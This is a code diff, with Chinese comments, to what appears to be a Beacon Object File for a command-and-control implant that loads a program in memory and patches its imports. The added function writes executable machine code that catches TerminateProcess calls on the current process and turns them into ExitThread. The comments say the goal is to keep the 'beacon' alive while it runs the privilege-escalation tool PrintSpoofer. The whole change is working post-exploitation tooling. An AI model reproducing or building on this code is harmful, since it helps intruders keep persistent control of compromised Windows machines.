@@ -83,6 +83,28 @@ static BYTE* MakeRetStub(void* val)
     p[10] = 0xC3;                                   /* ret */
     return p;
 }
+/* PrintSpoofer 这类动态 CRT 的 exe 退出走的是 TerminateProcess(GetCurrentProcess(), code)，
+   不是 ExitProcess。不拦它 → CRT 一返回就把整个 beacon 干掉（本地实测 agent 退出码 0）。
+   桩：rcx==-1（当前进程伪句柄）时改成 ExitThread(edx)；否则跳回真正的 TerminateProcess。 */
+static BYTE* MakeTermStub(void* realFn)
+{
+    HMODULE hk = KERNEL32$LoadLibraryA("kernel32.dll");
+    void* pExitThread = (void*)KERNEL32$GetProcAddress(hk, "ExitThread");
+    BYTE* p = (BYTE*)KERNEL32$VirtualAlloc(NULL, 48, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!p || !pExitThread || !realFn) return NULL;
+    int o = 0;
+    p[o++] = 0x48; p[o++] = 0x83; p[o++] = 0xF9; p[o++] = 0xFF;   /* cmp rcx, -1 */
+    p[o++] = 0x75; p[o++] = 0x0E;                                 /* jne +14 */
+    p[o++] = 0x89; p[o++] = 0xD1;                                 /* mov ecx, edx */
+    p[o++] = 0x48; p[o++] = 0xB8;
+    *(unsigned long long*)(p + o) = (unsigned long long)pExitThread; o += 8;
+    p[o++] = 0xFF; p[o++] = 0xE0;                                 /* jmp rax */
+    p[o++] = 0x48; p[o++] = 0xB8;
+    *(unsigned long long*)(p + o) = (unsigned long long)realFn; o += 8;
+    p[o++] = 0xFF; p[o++] = 0xE0;                                 /* jmp rax */
+    return p;
+}
+
 static BYTE* MakeExitStub(void)
 {
     if (g_exitStub) return g_exitStub;
@@ -282,6 +304,8 @@ void go(char* args, int len)
                         thunk[i] = (ULONG_PTR)MakeRetStub(g_cmdW);
                     else if (eqstr(fname, "ExitProcess"))
                         thunk[i] = (ULONG_PTR)MakeExitStub();
+                    else if (eqstr(fname, "TerminateProcess"))
+                        thunk[i] = (ULONG_PTR)MakeTermStub((void*)KERNEL32$GetProcAddress(h, "TerminateProcess"));
                     else
                         thunk[i] = (ULONG_PTR)KERNEL32$GetProcAddress(h, fname);
                 }
